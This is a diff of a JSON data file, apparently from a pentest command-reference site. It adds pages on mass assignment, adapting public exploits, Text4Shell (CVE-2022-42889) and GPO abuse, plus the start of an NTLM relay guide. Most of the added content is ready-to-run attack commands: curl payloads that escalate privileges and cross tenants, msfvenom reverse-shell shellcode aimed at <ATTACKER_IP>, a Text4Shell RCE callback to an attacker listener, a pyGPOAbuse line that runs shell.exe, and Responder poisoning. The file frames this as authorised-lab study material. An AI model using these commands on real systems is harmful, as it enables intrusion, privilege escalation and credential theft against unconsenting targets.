+   "stepCount": 8,
+   "commandCount": 10
   },
   {
    "slug": "idor",
@@ -19539,6 +20391,373 @@
    "commandCount": 6
   },
   {
+   "slug": "mass-assignment",
+   "title": "Mass Assignment — Complete Command Reference",
+   "navTitle": "",
+   "icon": "🧩",
+   "sector": "web",
+   "group": "web",
+   "groupLabel": "Web Attacks",
+   "kind": "web",
+   "order": 105,
+   "reviewed": "2026-12-11",
+   "tags": [
+    "massassign"
+   ],
+   "description": "mass assignment is a server that binds more of your JSON than the form was supposed to send. You add `role`, `is_admin` or `tenant_id` to an otherwise ordinary profile update and the framework writes it to the model. The tell is a response model that exposes fields the UI never shows; the proof is a second read showing the value persisted.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "mass-assignment-detect-mass-assignment",
+     "title": "Detect mass assignment",
+     "rawTitle": "Detect mass assignment",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "mass-assignment-01",
+       "n": "01",
+       "title": "Read the model before you write it",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" -H \"Cookie: <COOKIE_VALUE>\" | jq .\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" -H \"Authorization: Bearer <TOKEN>\" | jq ."
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "fields the form never asked for: `role`, `is_admin`, `isAdmin`, `admin`, `verified`, `email_verified`, `plan`, `tier`, `credits`, `balance`, `permissions`, `org_id`, `tenant_id`, `owner_id`, `account_type`, `approved`, `two_factor_enabled`.",
+        "decision": "the read model exposes a privileged field → send it on the next write (Step 03). The model is minimal → look for nested objects, bulk endpoints and registration payloads instead.",
+        "next": "Step 02.",
+        "mistake": "trusting the HTML form. The API model is usually wider than the form; `jq 'paths(scalars)'` on a response lists every field name you can try.",
+        "evidence": "the read response, and the exact field names you intend to write."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "massassign",
+       "tags": [
+        "massassign"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "mass-assignment-02",
+       "n": "02",
+       "title": "Baseline a legitimate update",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X PATCH \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" \\\n  -H \"Content-Type: application/json\" -H \"Cookie: <COOKIE_VALUE>\" \\\n  -d '{\"display_name\":\"canary-1337\"}' -D /tmp/ma-headers.txt\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" -H \"Cookie: <COOKIE_VALUE>\" | jq ."
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the successful status code, the response model, and which fields the server echoes back.",
+        "decision": "the update returns the full model → that is your field map for Step 03. It returns only the changed field → read the model again with Step 01 before probing.",
+        "next": "Step 03.",
+        "mistake": "probing privileged fields before you know a normal write succeeds. If the write path is broken, every probe looks like a rejection.",
+        "evidence": "the baseline request, the status code and the read-back."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "massassign",
+       "tags": [
+        "massassign"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "mass-assignment-03",
+       "n": "03",
+       "title": "Add privileged fields",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X PATCH \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" \\\n  -H \"Content-Type: application/json\" -H \"Cookie: <COOKIE_VALUE>\" \\\n  -d '{\"display_name\":\"canary-1337\",\"role\":\"admin\",\"is_admin\":true,\"isAdmin\":true,\"admin\":true,\"verified\":true,\"email_verified\":true,\"plan\":\"enterprise\",\"credits\":99999}'"
+        },
+        {
+         "lang": "bash",
+         "code": "# nested and framework-shaped variants when flat keys are stripped\ncurl -sS -X PATCH \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" \\\n  -H \"Content-Type: application/json\" -H \"Cookie: <COOKIE_VALUE>\" \\\n  -d '{\"user\":{\"role\":\"admin\",\"verified\":true}}'\ncurl -sS -X POST \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" \\\n  -H \"Content-Type: application/x-www-form-urlencoded\" -H \"Cookie: <COOKIE_VALUE>\" \\\n  --data-urlencode \"user[role]=admin\" --data-urlencode \"user[verified]=true\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`200`/`204` rather than `422`; a response model that now says `\"role\":\"admin\"`; validation errors that name the exact field (`unknown field role` tells you the binding is allow-listed).",
+        "decision": "the field is echoed or accepted → confirm persistence in Step 04. An unknown-field error → the request object is allow-listed; try the nested shape, a bulk endpoint, or the registration/import path.",
+        "next": "Step 04.",
+        "mistake": "stopping at the response body. Many frameworks filter the response DTO and still persist the extra field.",
+        "evidence": "the request with the added keys, the status, and the response body."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "massassign",
+       "tags": [
+        "massassign"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "mass-assignment-04",
+       "n": "04",
+       "title": "Prove the value persisted",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" -H \"Cookie: <COOKIE_VALUE>\" | jq '.role, .is_admin, .verified, .plan'\ncurl -sS -i \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" -H \"Cookie: <COOKIE_VALUE>\" | head -20"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the privileged value on a fresh read, a new menu item, or an admin-only endpoint that now answers `200` instead of `403`.",
+        "decision": "the value persisted and an admin action succeeds → full mass-assignment takeover; record the before/after. It persisted but nothing changed → look for the authorisation check that still blocks you (that may be a separate finding).",
+        "next": "Step 05 if ownership fields exist, otherwise evidence capture.",
+        "mistake": "logging out and back in and assuming a fresh session proves persistence. Query the resource itself; do not rely on the UI.",
+        "evidence": "the read-back with the privileged value, and the admin response."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "massassign",
+       "tags": [
+        "massassign"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "mass-assignment-05",
+       "n": "05",
+       "title": "Move ownership and tenant keys",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X PATCH \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" \\\n  -H \"Content-Type: application/json\" -H \"Cookie: <COOKIE_VALUE>\" \\\n  -d '{\"org_id\":\"<TARGET_ACCOUNT>\",\"tenant_id\":\"<TARGET_ACCOUNT>\",\"owner_id\":\"<TARGET_ACCOUNT>\"}'\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" -H \"Cookie: <COOKIE_VALUE>\" | jq ."
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a write that repoints your object at another tenant, or a read after the write that returns someone else's data.",
+        "decision": "the object moved and you can read the other tenant's data → cross-tenant mass assignment; that is a high-impact finding on its own. The write is rejected → ownership keys are protected; keep the privilege result from Step 04.",
+        "next": "evidence capture.",
+        "mistake": "changing `tenant_id` on your own profile and calling it IDOR without reading the other tenant's object. The impact is the cross-tenant read, not the field write.",
+        "evidence": "the write, the read, and proof the data belongs to another account."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "massassign",
+       "tags": [
+        "massassign"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "mass-assignment-06",
+       "n": "06",
+       "title": "Try the other binding surfaces",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS -X POST \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" \\\n  -H \"Content-Type: application/json\" \\\n  -d '{\"email\":\"canary@example.com\",\"password\":\"<PASSWORD>\",\"role\":\"admin\",\"verified\":true}'\ncurl -sS -X POST \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" \\\n  -H \"Content-Type: application/json\" -H \"Cookie: <COOKIE_VALUE>\" \\\n  -d '{\"mutation\":\"mutation { updateUser(input:{id:\\\"<RID>\\\", role: ADMIN}) { id role } }\"}'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "registration, invite, import, bulk-update and GraphQL mutations that bind input to the same model but skip the profile-path allow-list.",
+        "decision": "one of these accepts the key → that is the bypass for an allow-listed profile endpoint; document the exact surface. None accept it → the model is consistently protected on every write path you can reach.",
+        "next": "evidence capture.",
+        "mistake": "testing only `PATCH /profile`. Registration and bulk endpoints frequently share the model but not the validation.",
+        "evidence": "the surface, the request, and the persisted value."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "massassign",
+       "tags": [
+        "massassign"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "mass-assignment-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Read model exposes `role`",
+         "Write it (Step 03)",
+         "Assume the write path allows it"
+        ],
+        [
+         "`422` names the field as unknown",
+         "Try nested/bulk/registration (Step 06)",
+         "Repeat the same flat body"
+        ],
+        [
+         "Response filters the field",
+         "Read it back (Step 04)",
+         "Conclude it was dropped"
+        ],
+        [
+         "Admin endpoint now answers",
+         "Prove an admin action (Step 04)",
+         "Stop at the field value"
+        ],
+        [
+         "`tenant_id` writable",
+         "Cross-tenant read (Step 05)",
+         "Report only the write"
+        ],
+        [
+         "Nothing persists",
+         "Model is allow-listed",
+         "Report a theoretical issue"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "mass-assignment-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`422 unknown field`",
+         "Allow-list on the input DTO",
+         "Use the nested or bulk surface (Step 06)"
+        ],
+        [
+         "`200` but value unchanged",
+         "Response DTO filters output",
+         "Read the resource directly"
+        ],
+        [
+         "Field rejected only for non-admins",
+         "Field-level authorisation",
+         "Try the registration path or a different role"
+        ],
+        [
+         "Works in the UI, not in curl",
+         "CSRF token missing",
+         "Copy the token and cookie from the working request"
+        ],
+        [
+         "GraphQL rejects the field",
+         "Input type is explicit",
+         "Enumerate the input type; do not guess field names"
+        ],
+        [
+         "Value resets at next login",
+         "Derived from an external IdP",
+         "Check the identity source; the app may sync it back"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "mass-assignment-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The read model showing the privileged field.",
+        "The baseline write and the privileged write, with status codes.",
+        "The second read proving the value persisted.",
+        "The admin action or cross-tenant read that the value unlocked.",
+        "The exact binding surface (profile, registration, bulk or GraphQL)."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "mass-assignment-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "OWASP mass assignment:",
+        "PortSwigger API testing — mass assignment:",
+        "`man curl`, `jq --help`."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "mass-assignment-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `curl` and `jq`. No target was contacted, so every step is **Documented**. Binding behaviour depends on the framework (strong parameters, serializers, DTOs, input types); Steps 05–06 are **Conditional** and only run on an authorised lab."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 6,
+   "commandCount": 7
+  },
+  {
    "slug": "login-bruteforce",
    "title": "Login Brute Forcing — Hydra & Medusa",
    "navTitle": "",
@@ -20861,6 +22080,110 @@
        "tags": [
         "exploitation"
        ]
+      },
+      {
+       "type": "step",
+       "id": "exploit-research-15",
+       "n": "15",
+       "title": "Patch the values the exploit was written for",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "cp exploit.c exploit-work.c\ngrep -nE '([0-9]{1,3}\\.){3}[0-9]{1,3}|localhost|127\\.0\\.0\\.1|/var/www|C:\\\\\\\\|password|admin' exploit-work.c"
+        },
+        {
+         "lang": "bash",
+         "code": "# common substitutions, checked one at a time\nsed -i 's/192\\.168\\.1\\.10/<TARGET_IP>/g; s/4444/<LOCAL_PORT>/g' exploit-work.c\ngrep -nE '<TARGET_IP>|<LOCAL_PORT>' exploit-work.c"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the old address, port or credential left anywhere — including in a string that builds a URL or a UNC path.",
+        "decision": "every value now points at the target → compile and run. Values you cannot supply (offset, cookie, session token) → you are missing a reconnaissance step, not a code fix.",
+        "next": "Step 16 when the language or library breaks, otherwise compile (Step 13) and run.",
+        "mistake": "editing the only copy of the exploit, then losing the original when the patch makes it worse. Keep the pristine file.",
+        "evidence": "the diff of your changes and the substituted values."
+       },
+       "nextStep": "",
+       "notes": "Public exploits ship with the author's lab values. Before the first run, replace every one of them in a copy, never in the original file:\n**Purpose:** make the hardcoded target, port, path, credentials and payload length match the machine you enumerated.",
+       "tables": [],
+       "service": "exploitation",
+       "tags": [
+        "exploitation"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "exploit-research-16",
+       "n": "16",
+       "title": "Fix Python 2, missing modules and library drift",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "python3 -m py_compile exploit.py\n2to3 -w exploit.py\npython3 -m pip install -r requirements.txt"
+        },
+        {
+         "lang": "bash",
+         "code": "# the usual suspects when a 2018-era exploit runs on a current Kali\ngrep -nE 'print |except .*,.*:|urllib2|raw_input|xrange|impacket\\..*\\(|socket\\.setdefaulttimeout' exploit.py"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a `SyntaxError` from a Python 2 print, `ModuleNotFoundError` for an old package, or a `TypeError` from a changed impacket/socket signature.",
+        "decision": "`py_compile` succeeds → the syntax is fixed and you can debug behaviour. The API changed (impacket class renamed, `send` signature) → patch the call, not the whole tool, and note what you changed. The exploit needs a package that no longer exists → find the maintained fork before rewriting it yourself.",
+        "next": "Step 17 if the failure is in the payload, otherwise run against the target.",
+        "mistake": "running `2to3` on a file that is already Python 3 and then chasing the damage it did. Check with `python3 -m py_compile` first.",
+        "evidence": "the failing traceback, the patch, and the run that got past it."
+       },
+       "nextStep": "",
+       "notes": "**Purpose:** get an old exploit to load on the interpreter and library versions installed here, without rewriting its logic.",
+       "tables": [],
+       "service": "exploitation",
+       "tags": [
+        "exploitation"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "exploit-research-17",
+       "n": "17",
+       "title": "Rebuild the payload section",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f c -o /tmp/shellcode.c\nmsfvenom -p windows/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f python -v shellcode\nmsfvenom -p linux/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f raw -o /tmp/shellcode.bin\nxxd -p /tmp/shellcode.bin | tr -d '\\n'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a payload length that matches the buffer, no bad characters, and a `LHOST`/`LPORT` inside your own subnet.",
+        "decision": "the buffer overflows into the return address and the handler receives a shell → success. The service crashes at the same offset every time → the payload length or bad chars are wrong; regenerate and diff the length. The offset is wrong → re-derive it rather than guess.",
+        "next": "capture the working command and the shell as evidence.",
+        "mistake": "pasting new shellcode into an exploit whose padding was tuned to the old length. Recalculate the padding after regeneration.",
+        "evidence": "the msfvenom command, the payload length, and the handler log with the session."
+       },
+       "nextStep": "",
+       "notes": "**Purpose:** replace the author's shellcode with one built for your host and port, at the length the exploit's buffer expects.",
+       "tables": [],
+       "service": "exploitation",
+       "tags": [
+        "exploitation"
+       ]
       }
      ],
      "tables": []
@@ -20917,6 +22240,21 @@
          "Source exploit",
          "Compile static, read the usage (Steps 13-14)",
          "Assume defaults fit"
+        ],
+        [
+         "Hardcoded author values",
+         "Patch a copy (Step 15)",
+         "Edit the only copy"
+        ],
+        [
+         "Python 2 syntax error",
+         "`py_compile`, then `2to3` (Step 16)",
+         "Rewrite the tool"
+        ],
+        [
+         "Shellcode crashes the service",
+         "Regenerate and re-pad (Step 17)",
+         "Resend the same payload"
         ]
        ]
       }
@@ -21029,14 +22367,14 @@
      "blocks": [
       {
        "type": "p",
-       "text": "`searchsploit`, `msfvenom`, `msfconsole`, `rlwrap` and `nc` are installed here; their help and payload lists were checked, so those commands are **Syntax Checked**. Compilation and the Metasploit handler were not exercised against a live target, so those steps are **Documented**. No step is **Lab Tested**. Metasploit restrictions must be confirmed against the current official exam guide."
+       "text": "`searchsploit`, `msfvenom`, `msfconsole`, `rlwrap` and `nc` are installed here; their help and payload lists were checked, so those commands are **Syntax Checked**. Compilation and the Metasploit handler were not exercised against a live target, so those steps are **Documented**. Steps 15-17 were written from the usual failure modes of public exploits and syntax-checked against the local `sed`, `grep`, `2to3` and `msfvenom` help output; no exploit was run, so they are also **Documented**. No step is **Lab Tested**. Metasploit restrictions must be confirmed against the current official exam guide."
       }
      ],
      "tables": []
     }
    ],
-   "stepCount": 14,
-   "commandCount": 12
+   "stepCount": 17,
+   "commandCount": 17
   },
   {
    "slug": "shell-payloads",
@@ -26260,6 +27598,90 @@
      "tables": []
     },
     {
+     "id": "bleeding-edge-4a-text4shell-commons-text-interpolation-cve-2022-42889",
+     "title": "4a. Text4Shell — Commons Text interpolation (CVE-2022-42889)",
+     "rawTitle": "4a. Text4Shell — Commons Text interpolation (CVE-2022-42889)",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "A second string-lookup bug, this time in Apache Commons Text 1.5–1.9. Any application that passes user input to `StringSubstitutor` with the default interpolator evaluates `${script:}`, `${dns:}` and `${url:}` prefixes. It is the same shape as Log4Shell, with a different class and a smaller set of affected libraries — worth a probe whenever a Java service echoes your input back."
+      },
+      {
+       "type": "step",
+       "id": "bleeding-edge-24",
+       "n": "24",
+       "title": "Probe for Commons Text lookups",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" --get --data-urlencode 'q=${script:javascript:3*3}'\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" -H 'X-Api-Version: ${script:javascript:3*3}'\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" --get --data-urlencode 'q=${url:utf-8:http://<ATTACKER_IP>:<LOCAL_PORT>/t4s}'"
+        },
+        {
+         "lang": "bash",
+         "code": "# listener for the blind variant\npython3 -m http.server <LOCAL_PORT>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`9` where the literal expression should have been echoed, or a GET for `/t4s` in the listener log.",
+        "decision": "`9` or a callback → the interpolator is active; go to Step 25. Literal text only → not Commons Text, or the interpolator is disabled (`StringSubstitutor.createInterpolator()` is the vulnerable factory). A stack trace naming `commons-text` → record the version and confirm it is in the 1.5–1.9 range.",
+        "next": "Step 25.",
+        "mistake": "testing only query parameters. Headers, JSON bodies, filenames and template fields are all sinks if the application feeds them to the substitutor.",
+        "evidence": ""
+       },
+       "nextStep": "",
+       "notes": "**Purpose:** distinguish a real lookup from a reflected string. The arithmetic result and the callback both prove evaluation; the literal `${...}` proves only reflection.",
+       "tables": [],
+       "service": "ad",
+       "tags": [
+        "ad"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "bleeding-edge-25",
+       "n": "25",
+       "title": "Escalate to command execution",
+       "priority": "Conditional",
+       "priorityRaw": "Conditional",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "curl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" --get \\\n  --data-urlencode 'q=${script:javascript:java.lang.Runtime.getRuntime().exec(\"curl http://<ATTACKER_IP>:<LOCAL_PORT>/rce\")}'"
+        },
+        {
+         "lang": "bash",
+         "code": "# when JavaScript is unavailable in the JVM, request a class through the script engine\ncurl -sS \"http://<TARGET_IP>:<TARGET_PORT>/<PATH>\" --get \\\n  --data-urlencode 'q=${script:javascript:new java.lang.ProcessBuilder(\"id\").start()}'"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a GET for `/rce` in the listener log, or a process start visible in the application log. The response body usually stays unchanged.",
+        "decision": "callback arrives → RCE confirmed; capture the JVM version and the `commons-text` version for the report. No callback → the engine may run with a security manager or a stripped script engine; fall back to `${url:}` or `${dns:}` exfiltration of data you can already read.",
+        "next": "stop, clean up the listener, and document. The affected versions and mitigation belong in the report.",
+        "mistake": "expecting the command output in the HTTP response. `exec` returns nothing to the substitutor; use a callback or write to a file you can read through the app.",
+        "evidence": ""
+       },
+       "nextStep": "",
+       "notes": "**Purpose:** turn the lookup into a process start and prove it out of band, because the command's stdout is not returned through the substitutor.",
+       "tables": [],
+       "service": "ad",
+       "tags": [
+        "ad"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
      "id": "bleeding-edge-mitigations",
      "title": "Mitigations",
      "rawTitle": "5. Mitigations",
@@ -26271,7 +27693,8 @@
         "Enable Extended Protection for Authentication **and** Require SSL, so Certificate Authority Web Enrollment and Certificate Enrollment Web Service only accept HTTPS.",
         "Disable NTLM authentication on Domain Controllers.",
         "Disable NTLM on AD CS servers via Group Policy.",
-        "Disable NTLM for IIS on AD CS servers running Web Enrollment and Certificate Enrollment Web Service."
+        "Disable NTLM for IIS on AD CS servers running Web Enrollment and Certificate Enrollment Web Service.",
+        "Upgrade Apache Commons Text to 1.10 or later, and never build the default `StringSubstitutor` interpolator from untrusted input."
        ]
       },
       {
@@ -26306,14 +27729,14 @@
      "blocks": [
       {
        "type": "p",
-       "text": "Commands, flags and argument order are reproduced from the HTB *Active Directory Enumeration & Attacks* section “Bleeding Edge Vulnerabilities”. Target-specific values (IP addresses, domain, credentials, hashes, certificate bodies) were replaced with this site's variables; the source's literal values remain visible in the output excerpts. Outputs are labelled **source excerpt** and were not produced on this machine. `impacket-smbserver`, `impacket-ntlmrelayx` and `impacket-rpcdump` exist here and the `secretsdump`/`rpcdump` flag spellings were checked, but no domain was attacked, no payload was executed and no ticket was requested for this page."
+       "text": "Commands, flags and argument order are reproduced from the HTB *Active Directory Enumeration & Attacks* section “Bleeding Edge Vulnerabilities”. Target-specific values (IP addresses, domain, credentials, hashes, certificate bodies) were replaced with this site's variables; the source's literal values remain visible in the output excerpts. Outputs are labelled **source excerpt** and were not produced on this machine. `impacket-smbserver`, `impacket-ntlmrelayx` and `impacket-rpcdump` exist here and the `secretsdump`/`rpcdump` flag spellings were checked, but no domain was attacked, no payload was executed and no ticket was requested for this page. The Text4Shell steps (24–25) were written from the CVE-2022-42889 advisory and the Commons Text lookup documentation; nothing was sent to a Java service, so they remain **Conditional** and **Documented**."
       }
      ],
      "tables": []
     }
    ],
-   "stepCount": 23,
-   "commandCount": 31
+   "stepCount": 25,
+   "commandCount": 35
   },
   {
    "id": "4011e51238b58119b91aee453db12b4c",
@@ -32663,12 +34086,16 @@
         {
          "lang": "cmd",
          "code": "bloodyAD --host <DOMAIN_CONTROLLER_IP> -d <DOMAIN> -u <USER> -p <PASSWORD> add genericAll '<GPO_NAME>' '<USER>'"
+        },
+        {
+         "lang": "bash",
+         "code": "# Linux alternative: write the same computer task from Kali, no Windows host needed\npygpoabuse <DOMAIN>/<USERNAME>:<PASSWORD> -gpo '<GPO_NAME>' -command 'cmd.exe /c C:\\temp\\shell.exe'\npygpoabuse <DOMAIN>/<USERNAME>:<PASSWORD> -gpo '<GPO_NAME>' -command 'cmd.exe /c C:\\temp\\shell.exe' -dc-ip <DOMAIN_CONTROLLER_IP>"
         }
        ],
        "outputs": [],
        "fields": {
         "purpose": "use control of a Group Policy Object to run a command on a privileged computer.",
-        "prereqs": "write access to a GPO linked to an OU containing the target; SharpGPOAbuse or BloodyAD.",
+        "prereqs": "write access to a GPO linked to an OU containing the target; SharpGPOAbuse, BloodyAD or pyGPOAbuse (Linux).",
         "lookFor": "a GPO you can edit and a computer that applies it.",
         "decision": "the task is created → wait for policy refresh or trigger it. No GPO rights → continue with DCSync or credential reuse.",
         "next": "check for DCSync rights.",
@@ -33063,7 +34490,7 @@
     }
    ],
    "stepCount": 88,
-   "commandCount": 119
+   "commandCount": 120
   },
   {
    "id": "4011e51238b5812b8f0ff91bb7e3b3ff",
@@ -38191,6 +39618,461 @@
    "commandCount": 9
   },
   {
+   "slug": "ntlm-relay",
+   "title": "LLMNR, NBT-NS and NTLM Relay — Complete Command Reference",
+   "navTitle": "NTLM Relay",
+   "icon": "🪞",
+   "sector": "tradecraft",
+   "group": "tradecraft",
+   "groupLabel": "Credentials & Pivoting",
+   "kind": "workflow",
+   "order": 60,
+   "reviewed": "2026-12-11",
+   "tags": [
+    "ntlm"
+   ],
+   "description": "NTLM relay is a race you win by controlling the network in the middle. Poison a broadcast name lookup, make a Windows host authenticate to you, and forward that authentication to a service that accepts it. The whole play depends on two conditions: the victim trusts your answer, and the relay target does not require SMB signing, LDAP signing or channel binding. Check both before you poison anything.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "ntlm-relay-detect-the-conditions",
+     "title": "Detect the conditions",
+     "rawTitle": "Detect the conditions",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "ntlm-relay-01",
+       "n": "01",
+       "title": "Map signing and name-resolution exposure",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo nmap --script smb2-security-mode -p 445 <TARGET_IP>\nnetexec smb <INTERNAL_SUBNET> -u '' -p '' --gen-relay-list relay-targets.txt\ncat relay-targets.txt"
+        },
+        {
+         "lang": "bash",
+         "code": "# LDAP signing and channel binding are server-side policy; read them over LDAP\nldapsearch -x -H \"ldap://<DOMAIN_CONTROLLER_IP>\" -D '<USERNAME>@<DOMAIN>' -w '<PASSWORD>' \\\n  -b \"\" -s base \"(objectClass=*)\" supportedControl"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`Message signing enabled but not required` on hosts in `relay-targets.txt`, and an LDAP server that does not enforce signing or channel binding.",
+        "decision": "a host with signing not required → SMB relay is viable (Step 05). LDAP without signing → delegation or ACL relay may be better (Step 06). Everything requires signing → only HTTP/ADCS relay remains (Step 07); move on if no CA is exposed.",
+        "next": "Step 02.",
+        "mistake": "relaying to a Domain Controller and wondering why SMB signing blocks it. DCs sign SMB by default; member servers and workstations are the usual targets.",
+        "evidence": "the `smb2-security-mode` output, `relay-targets.txt`, and the LDAP policy you checked."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ntlm",
+       "tags": [
+        "ntlm"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ntlm-relay-02",
+       "n": "02",
+       "title": "Watch the broadcast traffic before poisoning",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo tcpdump -i <INTERFACE> -n -c 50 'udp port 5355 or udp port 137 or udp port 5353'\nsudo responder -I <INTERFACE> -A -v"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "LLMNR (`5355`), NBT-NS (`137`) and mDNS (`5353`) queries for names that do not resolve, and NTLM challenge/response pairs in the Responder analysis output.",
+        "decision": "queries appear and hosts answer with NTLM → poisoning will produce hashes (Step 05). No traffic → the segment may already resolve everything through DNS; try a different VLAN or fall back to a coercion trigger.",
+        "next": "Step 03.",
+        "mistake": "poisoning in a quiet segment and assuming the tool is broken. Confirm there is traffic to capture first.",
+        "evidence": "the capture summary and the names being requested."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "ntlm",
+       "tags": [
+        "ntlm"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ntlm-relay-03",
+       "n": "03",
+       "title": "Configure Responder for relay, not cracking",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
